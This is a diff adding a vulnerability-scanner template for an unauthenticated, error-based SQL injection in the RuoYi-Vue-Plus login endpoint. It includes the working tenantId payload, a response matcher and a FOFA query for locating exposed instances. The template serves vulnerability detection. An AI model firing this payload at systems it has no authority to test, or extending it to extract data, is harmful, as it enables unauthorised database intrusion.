@@ -1,0 +1,39 @@
+id: ruoyi-vue-plus-auth-login-sql-injection
+
+info:
+  name: RuoYi-Vue-Plus 登录接口 SQL注入
+  author: Tjpan
+  severity: high
+  classification:
+    cwe-id:
+      - 89
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:L
+    cvss-score: 8.3
+  tags: ruoyi, sql-injection, error-based, unauth
+  metadata:
+    fofa-query: body="RuoYi-Vue-Plus后台管理框架"
+    product: RuoYi-Vue-Plus
+    version: "5.X"
+
+http:
+  - raw:
+      - |-
+        POST /auth/login HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Encoding: gzip
+        Connection: keep-alive
+        Content-Type: application/json
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36
+
+        {
+          "clientId": "e5cd7e4891bf95d1d19206ce24a7b32e",
+          "grantType": "password",
+          "tenantId": "000000' AND extractvalue(1,concat(0x7e,(SELECT version()))) AND '1'='1",
+          "username": "test",
+          "password": "test123"
+        }
+
+    matchers:
+      - type: dsl
+        dsl:
+          - contains(body, 'XPATH syntax error')
